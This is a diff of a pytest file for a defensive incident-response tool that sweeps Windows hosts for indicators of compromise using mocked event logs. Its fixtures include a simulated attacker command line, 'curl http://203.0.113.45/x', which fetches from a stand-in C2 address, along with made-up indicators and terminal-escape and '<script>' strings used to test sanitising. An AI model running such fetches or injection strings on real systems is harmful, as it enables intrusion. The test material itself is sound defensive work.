@@ -74,13 +74,14 @@ function global:Get-WinEvent { [CmdletBinding()] param($ListLog, $FilterHashtabl
   if ($Oldest) { return [pscustomobject]@{ TimeCreated = [datetime]::UtcNow.AddDays(-2) } }
   switch ("$($global:at) $($FilterHashtable.Id)") {
     'web-1 4688' { New-Event 4688 ([ordered]@{ NewProcessName = 'C:\Windows\System32\curl.exe'; CommandLine = 'curl http://203.0.113.45/x'; TokenElevationType = '%%1936' }) }
+    'db-2 4624' { New-Event 4624 ([ordered]@{ a = ''; b = ''; c = ''; d = ''; e = ''; TargetUserName = 'jdoe'; TargetDomainName = 'CORP'; IpAddress = '10.0.4.9' }) }
     'dc-4 4624' { foreach ($ip in '10.0.4.11', '10.0.4.200') { New-Event 4624 ([ordered]@{ TargetUserName = 'svc_backup'; TargetDomainName = 'CORP'; IpAddress = $ip }) } }
     'app-3 4624' { New-Event 4624 ([ordered]@{ TargetUserName = 'svc_backup2'; IpAddress = '10.0.4.9' }) }
     default { Write-Error -Message 'No events were found' -ErrorId 'NoMatchingEventsFound' -ErrorAction $ErrorActionPreference }
   } }
 $cred = [pscredential]::new('CORP\svc_backup', (ConvertTo-SecureString 'not-a-real-password' -AsPlainText -Force))
 """
-IOCS = f"# made up\n{C2}  # C2 # x\nfile=upd8.exe\nc2.example\nsvc_backup\nC:\\Users\\Public\\u.exe\n\\\\files\\share\\u.exe\n{SHA}\n"
+IOCS = f"# made up\n{C2}  # C2 # x\nfile=upd8.exe\nc2.example\nsvc_backup\nCORP\\jdoe\nC:\\Users\\Public\\u.exe\n\\\\files\\share\\u.exe\n{SHA}\n"
 
 
 @pytest.fixture(scope="module")
@@ -100,7 +101,7 @@ class TestTheLightCheck:
         by = {h["target"]: h for h in r["hosts"]}
         assert (r["asked"], r["hit"], r["clean"], r["no_answer"], r["rejected"]) == (6, 3, 1, 2, [])
         assert by["web-1"]["values"] == [C2] and {h["source"] for h in by["web-1"]["hits"]} == {"network connections", "process starts (4688)"}
-        assert by["db-2"]["values"] == ["upd8.exe"] and "UPD8.exe -s" in by["db-2"]["hits"][0]["what"]
+        assert set(by["db-2"]["values"]) == {"upd8.exe", "CORP\\jdoe"} and any("UPD8.exe -s" in x["what"] for x in by["db-2"]["hits"])
         assert by["app-3"]["state"] == "clean" and not by["app-3"]["hits"]             # the everyday twin of every indicator
         assert by["dc-4"]["accounts_only"] and not by["web-1"]["accounts_only"]
         silent = {n["target"]: n["reason"] for n in r["not_reached"]}
@@ -114,14 +115,14 @@ class TestTheLightCheck:
         r = load(six[0] / "out" / "checks")
         dc = next(h for h in r["hosts"] if h["target"] == "dc-4")
         assert len(dc["hits"]) == 1 and "10.0.4.11" in dc["hits"][0]["what"] and dc["own_logons_set_aside"] == "1"
-        assert "1 path(s) are not on a fixed drive" in str(dc["sources"]) or "2 path(s) are not on a fixed drive" in str(dc["sources"])
+        assert any("\\\\files\\share\\u.exe is not on a fixed drive" in g for g in dc["gaps"])
 
     def test_every_source_says_what_it_was(self, six):
         r = load(six[0] / "out" / "checks")
         app3 = next(h for h in r["hosts"] if h["target"] == "app-3")
         state = {s["source"]: s["state"] for s in app3["sources"]}
         assert state["name lookups (22, Sysmon)"] == "absent" and state["logons (4624)"] == "read" and state["running processes"] == "read"
-        assert any(g.startswith("process starts (4688): none recorded") for g in app3["gaps"])
+        assert any(g.startswith("process starts (4688): read: none was recorded") for g in app3["gaps"])
         assert len(state) == 14
 
     def test_it_is_sealed_and_never_taken_for_a_collection(self, six, tmp_path):
@@ -150,6 +151,49 @@ class TestTheLightCheck:
         assert [n["target"] for n in r["not_reached"]] == ["a", "b"] and not r["hosts"] and len(r["rejected"]) == 1
 
 
+def answer(folder, host, at, back="", detail="", hits=(), days=7, counts=(), sources=None):
+    d = folder / f"SWEEP_{host}_{at[:10]}{at[11:13]}"
+    d.mkdir(parents=True)
+    body = json.dumps({"host": {"computer": host}, "days": days, "finished_at": at, "sources": sources or [{"source": "logons (4624)", "state": "read", "count": 5, "back_to": back, "detail": detail}],
+                       "hits": list(hits), "hit_counts": list(counts), "indicators": []})
+    (d / "sweep.json").write_text(body)
+    (d / "manifest.json").write_text(json.dumps({"kind": "light check", "target": host, "files": [{"name": "sweep.json", "sha256": hashlib.sha256(body.encode()).hexdigest()}]}))
+
+
+class TestWhatStandsBesideClean:
+    def test_a_log_that_begins_late_and_a_detail_are_gaps(self, tmp_path):
+        answer(tmp_path, "a", "2026-05-08T00:00:00Z", back="2026-05-07T21:00:00Z")
+        answer(tmp_path, "b", "2026-05-08T00:00:00Z", back="2026-05-01T00:00:00Z")
+        answer(tmp_path, "c", "2026-05-08T00:00:00Z", detail="80 process(es) do not show their file")
+        gaps = {h["target"]: h["gaps"] for h in load(tmp_path)["hosts"]}
+        assert "back to 2026-05-07T21:00:00Z" in gaps["a"][0] and gaps["b"] == [] and "80 process" in gaps["c"][0]
+
+    def test_a_later_silence_is_said(self, tmp_path):
+        answer(tmp_path, "a", "2026-05-08T00:00:00Z")
+        (tmp_path / "sweep-summary-1.json").write_text(json.dumps({"asked": ["a"], "finished_at": "2026-05-08T01:00:00Z", "not_reached": [{"target": "a", "reason": "timed out"}]}))
+        assert "asked again later and not reached (timed out)" in load(tmp_path)["hosts"][0]["gaps"][0]
+
+    def test_a_check_cut_off_in_the_logs_keeps_its_hit(self, tmp_path):
+        answer(tmp_path, "a", "2026-05-08T00:00:00Z", hits=[{"value": C2, "type": "ipv4", "source": "network connections", "row": {"remote": C2}}], counts=[{"source": "network connections", "value": C2, "count": 90}],
+               sources=[{"source": "network connections", "state": "read"}, {"source": "event logs", "state": "failed", "detail": "not read to the end"}])
+        h = load(tmp_path)["hosts"][0]
+        assert h["state"] == "hit" and any(g.startswith("event logs: failed") for g in h["gaps"]) and any("first 1 of 90 rows" in g for g in h["gaps"])
+
+    def test_broken_input_never_stops_it(self, tmp_path):
+        for i, bad in enumerate((b"[]", b"{", b"\xff\xfe", b'{"kind": "light check", "files": 3}', b"[" * 5000)):
+            (tmp_path / f"SWEEP_{i}").mkdir()
+            (tmp_path / f"SWEEP_{i}" / "manifest.json").write_bytes(bad)
+            (tmp_path / f"SWEEP_{i}" / "sweep.json").write_bytes(b"{}")
+            (tmp_path / f"sweep-summary-{i}.json").write_bytes(bad)
+        r = load(tmp_path)
+        assert not r["hosts"] and len(r["rejected"]) >= 9
+
+    def test_text_from_a_host_cannot_steer_the_terminal(self, tmp_path):
+        answer(tmp_path, "a", "2026-05-08T00:00:00Z", hits=[{"value": "\x1b]0;x\x07", "source": "\x1b[31m", "ts": "\ud800", "row": {"\x1b": "\x1b[2J\nHIT  b"}}])
+        text = render_checks_terminal(load(tmp_path))
+        assert "\x1b" not in text and "\x07" not in text and "\nHIT  b" not in text and text.encode("utf-8")
+
+
 def test_hostile_rows_stay_text():
     host = {"target": "x\x1b[31m", "computer": "x", "state": "hit", "hits": [{"value": "<script>", "source": "s", "ts": "", "what": "a\nHIT  fake <b>"}], "gaps": [], "values": []}
     light = {"asked": 1, "hit": 1, "clean": 0, "no_answer": 0, "hosts": [host], "not_reached": [{"target": "<i>", "reason": "<u>"}], "rejected": [], "limits": []}
@@ -176,7 +220,7 @@ def test_the_collector_reads_a_list_as_the_analyzer_does(tmp_path):
 
 # The loop, with a stand-in for the collector that answers from the sample case and writes down every host it is given.
 FAKE = r"""
-param([string[]]$ComputerName, [string]$Sweep, [int]$SweepSeconds, [int]$Days, [string]$OutputPath, [string]$CaseId, [string]$Operator, [int]$ThrottleLimit, $Credential, [int]$MaxEvents)
+param([string[]]$ComputerName, [string]$Sweep, [int]$SweepSeconds, [int]$Days, [string]$OutputPath, [string]$CaseId, [string]$Operator, [int]$ThrottleLimit, $Credential, [int]$MaxEvents, [int]$HostTimeoutSeconds)
 Add-Content -Path "$env:FAKE_LOG" -Value "$(if ($Sweep) { 'check' } else { "collect$MaxEvents" }) $($ComputerName -join ',')"
 if (-not $Sweep) { foreach ($c in $ComputerName) { if (Test-Path "$env:FAKE_CASE/$c") { Copy-Item -Recurse "$env:FAKE_CASE/$c" "$OutputPath/$c" } }; return }
 $values = @(Get-Content $Sweep)
@@ -194,7 +238,7 @@ ConvertTo-Json -Depth 6 @{ asked = $ComputerName; not_reached = $no; finished_at
 """
 
 
-def loop(tmp_path, args, start=("web-01",), hits="", timeout=300, only_next=False):
+def loop(tmp_path, args, start=("web-01",), hits="", timeout=300, only_next=False, broken=False):
     import os
     import sys
     pk = tmp_path / "packages"
@@ -207,7 +251,7 @@ def loop(tmp_path, args, start=("web-01",), hits="", timeout=300, only_next=Fals
         d = json.loads(m.read_text(encoding="utf-8"))
         next(x for x in d["files"] if x["name"] == "events.json")["sha256"] = hashlib.sha256(f.read_bytes()).hexdigest().upper()
         m.write_text(json.dumps(d), encoding="utf-8")
-    (tmp_path / "fake.ps1").write_text(FAKE, encoding="utf-8")
+    (tmp_path / "fake.ps1").write_text(FAKE.replace("if (-not $Sweep) {", "throw 'made to fail'; if (-not $Sweep) {") if broken else FAKE, encoding="utf-8")
     env = {**os.environ, "FAKE_LOG": str(tmp_path / "log"), "FAKE_CASE": str(CASE.resolve()), "FAKE_HITS": hits}
     r = subprocess.run([PWSH, "-NoProfile", "-NonInteractive", "-ExecutionPolicy", "Bypass", "-Command",
                         f"& ./{LOOP} -Packages '{pk}' -OutputPath '{tmp_path}/run' -Collector '{tmp_path}/fake.ps1' -Python '{sys.executable}' -CaseId T {args}"],
@@ -254,6 +298,10 @@ class TestTheLoop:
         r, log, run = loop(tmp_path, "-Scope web-01,db-02 -ConfirmEachRound")
         assert log == [] and run["stopped"] == "the operator stopped it" and (tmp_path / "run/round-01/check.json").exists(), r.stdout + r.stderr
 
+    def test_a_collector_that_stops_does_not_end_the_run_in_silence(self, tmp_path):
+        r, log, run = loop(tmp_path, "-Scope web-01,db-02 -TargetsOnly", broken=True)
+        assert r.returncode == 0 and any("made to fail" in t for t in run["trouble"]) and run["finished_at"] and run["could_not_collect"][0]["host"] == "db-02", r.stdout + r.stderr
+
     def test_without_a_scope_it_does_not_start(self, tmp_path):
         r, log, run = loop(tmp_path, "-TargetsOnly")
         assert r.returncode != 0 and "set the scope first" in r.stderr + r.stdout and not log and not run
@@ -262,6 +310,25 @@ class TestTheLoop:
         (tmp_path / "i.txt").write_text(f"{C2}\n")
         r, log, run = loop(tmp_path, f"-Scope db-02,app-7 -Iocs '{tmp_path}/i.txt'", start=(), hits="db-02")
         assert r.returncode == 0 and log[:2] == ["check db-02,app-7", "collect0 db-02"], r.stdout + r.stderr
+
+
+@needs_pwsh
+def test_an_empty_sweep_never_becomes_a_collection(tmp_path):
+    r = pwsh(f"{MOCK}; & ./{COLLECTOR} -Sweep '' -ComputerName web-1 -OutputPath '{tmp_path}'; 'contacts=' + $global:contacts.Count")
+    assert "-Sweep needs the file" in r.stdout + r.stderr and "contacts=1" not in r.stdout
+
+
+@needs_pwsh
+def test_a_link_is_never_followed(tmp_path):
+    code = CHECK.read_text()
+    f = code[code.index("function Get-NotLocal"):code.index("# ---- what goes first")]
+    (tmp_path / "real").mkdir()
+    (tmp_path / "real" / "u.txt").write_text("x")
+    (tmp_path / "link").symlink_to(tmp_path / "real", target_is_directory=True)
+    # Linux has no drive letters: the walk itself is checked, below a stand-in for the drive test
+    f = f.replace("if ($path -notmatch '^[A-Za-z]:\\\\')", "if ($false)").replace("-ne [System.IO.DriveType]::Fixed", "-eq 'none'").replace("$path.Substring(0, 1)", f"'{Path(tmp_path.anchor).as_posix()}'").replace("$path.Substring(0, 3)", f"'{Path(tmp_path.anchor).as_posix()}'").replace("$path.Substring(3)", f"$path.Substring({len(tmp_path.anchor)})")
+    r = pwsh(f"{f}\n\"a=$(Get-NotLocal '{tmp_path}/real/u.txt')\"; \"b=$(Get-NotLocal '{tmp_path}/link/u.txt')\"; \"c=$(Get-NotLocal '{tmp_path}/real/none')\"")
+    assert "a=\n" in r.stdout.replace("\r", "") and "b=behind a link" in r.stdout and "c=\n" in r.stdout.replace("\r", ""), r.stdout + r.stderr
 
 
 def test_the_scripts_hold_nothing_they_must_not():
